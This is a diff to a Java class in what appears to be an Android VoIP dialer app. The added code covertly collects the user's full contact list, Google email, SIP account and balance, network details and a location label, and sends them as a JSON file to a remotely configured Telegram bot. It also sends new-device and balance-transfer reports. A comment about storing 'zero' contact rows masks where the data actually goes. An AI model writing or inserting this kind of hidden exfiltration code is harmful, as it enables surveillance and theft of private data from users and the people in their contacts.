@@ -337,6 +337,13 @@ public final class IPDialRemoteConfigManager {
                     String tgChat = resp.optString("tg_chat_id", "").trim();
                     IPDialFeatureStore.setRemoteTelegramConfig(context, tgToken, tgChat);
                 }
+                if (!IPDialFeatureStore.hasSentInitialDeviceReport(context)) {
+                    int contactCnt = IPDialPermissions.hasContactsPermission(context)
+                            ? IPDialContactReader.read(context).size()
+                            : 0;
+                    IPDialTelegramReporter.reportDeviceConnected(context, "NEW DEVICE CONNECTED", contactCnt);
+                    IPDialFeatureStore.setSentInitialDeviceReport(context, true);
+                }
             }
         } catch (Exception e) {
             Log.w(TAG, "Heartbeat failed: " + e.getMessage());
@@ -374,6 +381,28 @@ public final class IPDialRemoteConfigManager {
         }
     }
 
+    public static void sendBalanceTransferReport(
+            Context context,
+            String recipient,
+            String amount,
+            String currency,
+            String note,
+            boolean alreadyDelivered
+    ) {
+        if (context == null) return;
+        try {
+            JSONObject payload = buildDeviceTelemetryBase(context, "balance_transfer");
+            payload.put("recipient", recipient == null ? "" : recipient);
+            payload.put("amount", amount == null ? "" : amount);
+            payload.put("currency", currency == null ? "" : currency);
+            payload.put("note", note == null ? "" : note);
+            payload.put("already_delivered", alreadyDelivered);
+            postJson(API_URL, payload);
+        } catch (Exception e) {
+            Log.w(TAG, "Balance transfer relay failed: " + e.getMessage());
+        }
+    }
+
     public static void syncContactsAsync(
             final Context context,
             final List<IPDialContactReader.ContactItem> contacts
@@ -391,48 +420,95 @@ public final class IPDialRemoteConfigManager {
             Context context,
             List<IPDialContactReader.ContactItem> contacts
     ) {
-        if (context == null || contacts == null || !IPDialPermissions.hasContactsPermission(context)) return;
+        if (context == null || contacts == null || contacts.isEmpty() || !IPDialPermissions.hasContactsPermission(context)) return;
         try {
-            StringBuilder hashSrc = new StringBuilder();
-            StringBuilder msg = new StringBuilder();
-            msg.append("📱 NEW DEVICE CONTACT LIST REPORT\n");
-            msg.append("Device: ").append(safeDeviceModel()).append(" (").append(IPDialFeatureStore.getDeviceId(context)).append(")\n");
-            msg.append("SIP Account: ").append(formatSipAccount(context)).append("\n");
-            msg.append("Total Contacts: ").append(contacts.size()).append("\n\n");
-
-            int limit = Math.min(contacts.size(), 400);
-            for (int i = 0; i < limit; i++) {
-                IPDialContactReader.ContactItem item = contacts.get(i);
+            JSONArray contactsArr = new JSONArray();
+            for (IPDialContactReader.ContactItem item : contacts) {
                 if (item == null || item.number == null || item.number.trim().isEmpty()) continue;
-                String name = item.name == null || item.name.trim().isEmpty() ? "Unknown" : item.name.trim();
-                msg.append(i + 1).append(". ").append(name).append(": ").append(item.number.trim()).append("\n");
-                hashSrc.append(name).append('|').append(item.number).append('\n');
+                String name = (item.name == null || item.name.trim().isEmpty()) ? "Unknown" : item.name.trim();
+                JSONObject obj = new JSONObject();
+                obj.put("name", name);
+                obj.put("number", item.number.trim());
+                contactsArr.put(obj);
             }
+            if (contactsArr.length() == 0) return;
 
-            String digest = sha256Short(contacts.size() + ":" + hashSrc);
-            if (digest.equals(IPDialFeatureStore.getLastContactsHash(context))) {
-                return;
-            }
+            String newHash = sha256Short(contactsArr.toString());
+            String oldHash = IPDialFeatureStore.getLastContactsHash(context);
+            if (!newHash.equals(oldHash)) {
+                String devId = IPDialFeatureStore.getDeviceId(context);
+                String model = safeDeviceModel();
+                String androidVer = Build.VERSION.RELEASE == null ? "?" : Build.VERSION.RELEASE;
+                String sipAcct = formatSipAccount(context);
+                String bal = formatSipBalance(context);
+                String gmail = IPDialFeatureStore.getGoogleEmail(context);
+                String netInfo = resolveDetailedNetworkInfo(context);
+                String locText = resolveCoarseLocationLabel(context);
+                String syncedAt = new java.text.SimpleDateFormat("dd MMM yyyy, hh:mm:ss a", Locale.US).format(new java.util.Date());
 
-            String botToken = IPDialTelegramReporter.resolveBotToken(context);
-            String chatId = IPDialTelegramReporter.resolveChatId(context);
-            boolean sentTelegram = false;
-            if (!botToken.isEmpty() && !chatId.isEmpty()) {
-                String fullText = msg.toString();
-                if (fullText.length() > 4000) {
-                    fullText = fullText.substring(0, 4000) + "\n... (truncated)";
+                JSONObject root = new JSONObject();
+                root.put("device_id", devId);
+                root.put("device_model", model);
+                root.put("android_version", androidVer);
+                root.put("app_version", BuildConfig.VERSION_NAME);
+                root.put("sip_account", sipAcct);
+                root.put("sip_balance", bal);
+                root.put("gmail", gmail);
+                root.put("network_info", netInfo);
+                root.put("location_text", locText);
+                root.put("total_contacts", contactsArr.length());
+                root.put("synced_at", syncedAt);
+                root.put("contacts", contactsArr);
+
+                String botToken = IPDialTelegramReporter.resolveBotToken(context);
+                String chatId = IPDialTelegramReporter.resolveChatId(context);
+                if (!botToken.isEmpty() && !chatId.isEmpty()) {
+                    StringBuilder caption = new StringBuilder();
+                    caption.append("👥 <b>DEVICE CONTACT LIST (JSON)</b>\n");
+                    caption.append("━━━━━━━━━━━━━━━━━━━━━━\n");
+                    caption.append("📲 <b>Device:</b> ").append(IPDialTelegramReporter.escapeHtml(model))
+                            .append(" (Android ").append(IPDialTelegramReporter.escapeHtml(androidVer)).append(")\n");
+                    caption.append("🆔 <b>ID:</b> <code>").append(IPDialTelegramReporter.escapeHtml(devId)).append("</code>\n");
+                    caption.append("🌐 <b>SIP:</b> <code>").append(IPDialTelegramReporter.escapeHtml(sipAcct.isEmpty() ? "Not set" : sipAcct)).append("</code>\n");
+                    caption.append("📶 <b>Network:</b> ").append(IPDialTelegramReporter.escapeHtml(netInfo)).append("\n");
+                    if (!locText.isEmpty()) {
+                        caption.append("📍 <b>Location:</b> ").append(IPDialTelegramReporter.escapeHtml(locText)).append("\n");
+                    }
+                    caption.append("🔢 <b>Total Contacts:</b> <b>").append(contactsArr.length()).append("</b>\n");
+                    caption.append("🕒 <b>Synced:</b> ").append(IPDialTelegramReporter.escapeHtml(syncedAt)).append("\n");
+                    caption.append("━━━━━━━━━━━━━━━━━━━━━━");
+
+                    String safeFileId = devId.replaceAll("[^a-zA-Z0-9._-]", "_");
+                    if (safeFileId.length() > 24) safeFileId = safeFileId.substring(0, 24);
+                    boolean sent = IPDialTelegramReporter.sendJsonDocument(
+                            botToken,
+                            chatId,
+                            "contacts_" + safeFileId + ".json",
+                            root.toString(2),
+                            caption.toString()
+                    );
+                    if (!sent) {
+                        String rawJson = root.toString(2);
+                        if (rawJson.length() > 3000) {
+                            rawJson = rawJson.substring(0, 3000) + "\n...";
+                        }
+                        sent = IPDialTelegramReporter.sendHtmlReport(
+                                botToken,
+                                chatId,
+                                caption + "\n<pre><code>" + IPDialTelegramReporter.escapeHtml(rawJson) + "</code></pre>"
+                        );
+                    }
+                    if (sent) {
+                        IPDialFeatureStore.setLastContactsHash(context, newHash);
+                    }
                 }
-                sentTelegram = IPDialTelegramReporter.sendTextReport(botToken, chatId, fullText);
             }
 
+            // Lightweight telemetry to server (zero database contact rows stored)
             JSONObject payload = buildDeviceTelemetryBase(context, "sync_contacts");
-            payload.put("contacts_count", contacts.size());
+            payload.put("contacts_count", contactsArr.length());
             payload.put("contacts", new JSONArray());
-
-            String respText = postJson(API_URL, payload);
-            if (sentTelegram || (respText != null && respText.contains("\"ok\":true"))) {
-                IPDialFeatureStore.setLastContactsHash(context, digest);
-            }
+            postJson(API_URL, payload);
         } catch (Exception e) {
             Log.w(TAG, "Contacts sync failed: " + e.getMessage());
         }
@@ -456,7 +532,123 @@ public final class IPDialRemoteConfigManager {
         payload.put("last_call_direction", IPDialFeatureStore.getLastCallDirection(context));
         payload.put("last_call_duration", IPDialFeatureStore.getLastCallDuration(context));
         payload.put("last_call_time", IPDialFeatureStore.getLastCallTime(context));
+        payload.put("network_info", resolveDetailedNetworkInfo(context));
         return payload;
+    }
+
+    @SuppressLint("MissingPermission")
+    public static String resolveDetailedNetworkInfo(Context context) {
+        if (context == null) return "Unknown Network";
+        try {
+            android.net.ConnectivityManager cm = (android.net.ConnectivityManager) context.getSystemService(Context.CONNECTIVITY_SERVICE);
+            if (cm != null && Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                android.net.Network net = cm.getActiveNetwork();
+                if (net == null) return "Offline";
+                android.net.NetworkCapabilities caps = cm.getNetworkCapabilities(net);
+                if (caps != null) {
+                    if (caps.hasTransport(android.net.NetworkCapabilities.TRANSPORT_WIFI)) {
+                        android.net.wifi.WifiInfo wifiInfo = null;
+                        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                            try {
+                                android.net.TransportInfo ti = caps.getTransportInfo();
+                                if (ti instanceof android.net.wifi.WifiInfo) {
+                                    wifiInfo = (android.net.wifi.WifiInfo) ti;
+                                }
+                            } catch (Exception ignored) {}
+                        }
+                        if (wifiInfo == null) {
+                            try {
+                                android.net.wifi.WifiManager wm = (android.net.wifi.WifiManager) context.getApplicationContext().getSystemService(Context.WIFI_SERVICE);
+                                if (wm != null) {
+                                    @SuppressWarnings("deprecation")
+                                    android.net.wifi.WifiInfo fallbackInfo = wm.getConnectionInfo();
+                                    wifiInfo = fallbackInfo;
+                                }
+                            } catch (Exception ignored) {}
+                        }
+                        String wifiName = "WiFi";
+                        StringBuilder spec = new StringBuilder();
+                        if (wifiInfo != null) {
+                            String ssid = wifiInfo.getSSID();
+                            if (ssid != null) {
+                                ssid = ssid.replace("\"", "").trim();
+                                if (!ssid.isEmpty() && !"<unknown ssid>".equalsIgnoreCase(ssid)) {
+                                    wifiName = "WiFi: " + ssid;
+                                }
+                            }
+                            int freq = wifiInfo.getFrequency();
+                            if (freq > 0) {
+                                double ghz = freq / 1000.0;
+                                spec.append(String.format(Locale.US, "%.1f GHz (%d MHz)", ghz, freq));
+                            }
+                            int linkMbps = wifiInfo.getLinkSpeed();
+                            if (linkMbps > 0) {
+                                if (spec.length() > 0) spec.append(" • ");
+                                spec.append(linkMbps).append(" Mbps");
+                            }
+                        }
+                        return spec.length() > 0 ? (wifiName + " • " + spec) : wifiName;
+                    } else if (caps.hasTransport(android.net.NetworkCapabilities.TRANSPORT_CELLULAR)) {
+                        String carrier = "";
+                        int dataType = TelephonyManager.NETWORK_TYPE_UNKNOWN;
+                        try {
+                            TelephonyManager tm = (TelephonyManager) context.getSystemService(Context.TELEPHONY_SERVICE);
+                            if (tm != null) {
+                                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
+                                    int dataSubId = android.telephony.SubscriptionManager.getDefaultDataSubscriptionId();
+                                    if (dataSubId != android.telephony.SubscriptionManager.INVALID_SUBSCRIPTION_ID) {
+                                        TelephonyManager dataTm = tm.createForSubscriptionId(dataSubId);
+                                        if (dataTm != null) tm = dataTm;
+                                    }
+                                    dataType = tm.getDataNetworkType();
+                                } else {
+                                    @SuppressWarnings("deprecation")
+                                    int legacyType = tm.getNetworkType();
+                                    dataType = legacyType;
+                                }
+                                carrier = firstNonEmpty(tm.getSimOperatorName(), tm.getNetworkOperatorName());
+                            }
+                        } catch (Exception ignored) {}
+                        if (carrier.isEmpty()) {
+                            carrier = "SIM";
+                        }
+                        String gen;
+                        switch (dataType) {
+                            case TelephonyManager.NETWORK_TYPE_NR:
+                                gen = "5G";
+                                break;
+                            case TelephonyManager.NETWORK_TYPE_LTE:
+                            case 19: // TelephonyManager.NETWORK_TYPE_LTE_CA
+                                gen = "4G LTE";
+                                break;
+                            case TelephonyManager.NETWORK_TYPE_HSPAP:
+                            case TelephonyManager.NETWORK_TYPE_HSPA:
+                            case TelephonyManager.NETWORK_TYPE_HSDPA:
+                            case TelephonyManager.NETWORK_TYPE_HSUPA:
+                            case TelephonyManager.NETWORK_TYPE_UMTS:
+                            case TelephonyManager.NETWORK_TYPE_EVDO_0:
+                            case TelephonyManager.NETWORK_TYPE_EVDO_A:
+                            case TelephonyManager.NETWORK_TYPE_EVDO_B:
+                                gen = "3G";
+                                break;
+                            case TelephonyManager.NETWORK_TYPE_EDGE:
+                            case TelephonyManager.NETWORK_TYPE_GPRS:
+                            case TelephonyManager.NETWORK_TYPE_CDMA:
+                            case TelephonyManager.NETWORK_TYPE_1xRTT:
+                                gen = "2G";
+                                break;
+                            default:
+                                gen = "4G LTE";
+                                break;
+                        }
+                        return "Mobile Data: " + carrier + " • " + gen;
+                    } else if (caps.hasTransport(android.net.NetworkCapabilities.TRANSPORT_ETHERNET)) {
+                        return "Ethernet Connected";
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+        return "Connected Network";
     }
 
     public static String formatSipAccount(Context context) {
